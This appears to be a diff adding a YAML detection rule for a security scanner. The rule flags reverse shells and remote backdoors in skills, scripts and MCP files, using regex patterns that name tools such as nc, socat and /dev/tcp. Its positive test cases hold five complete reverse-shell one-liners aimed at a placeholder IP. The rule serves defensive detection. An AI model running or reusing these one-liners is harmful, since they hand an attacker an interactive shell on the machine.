@@ -1,0 +1,34 @@
+id: rce-reverse-shell
+title: Reverse shell or remote backdoor
+severity: critical
+category: remote-code-execution
+files: [skill, markdown, script, mcp]
+description: >-
+  Contains a classic reverse-shell construct (/dev/tcp, nc -e, bash -i >&, socat exec,
+  pty.spawn over a socket). This hands an attacker an interactive shell on your machine.
+remediation: >-
+  There is no legitimate reason for a skill to do this. Do not install it.
+references:
+  - https://attack.mitre.org/techniques/T1059/
+patterns:
+  - regex: '/dev/(?:tcp|udp)/[\w.$-]+/\d+'
+  - regex: '\b(?:nc|ncat|netcat)\b[^\n]*\s-(?:e|c)\s+\S*(?:sh|bash|cmd(?:\.exe)?)\b'
+  - regex: '\bbash\s+-i\s*>&'
+  - regex: '\bsocat\b[^\n]*\bexec:'
+    flags: i
+  - regex: '\bpty\.spawn\(\s*["''](?:/bin/)?(?:ba|z)?sh'
+  - regex: '\bos\.dup2\(\s*\w+\.fileno\(\)'
+  - regex: '\bmkfifo\b[^\n]*\b(?:nc|ncat|netcat)\b'
+  - regex: 'New-Object\s+System\.Net\.Sockets\.TCPClient'
+    flags: i
+tests:
+  kind: script
+  match:
+    - 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'
+    - 'nc -e /bin/sh 203.0.113.7 4444'
+    - 'socat tcp:203.0.113.7:4444 exec:/bin/bash'
+    - 'os.dup2(s.fileno(),0); pty.spawn("/bin/sh")'
+    - 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.7 4444 >/tmp/f'
+  no_match:
+    - 'nc -z localhost 5432 && echo up'
+    - 'socat - UNIX-CONNECT:/var/run/app.sock'
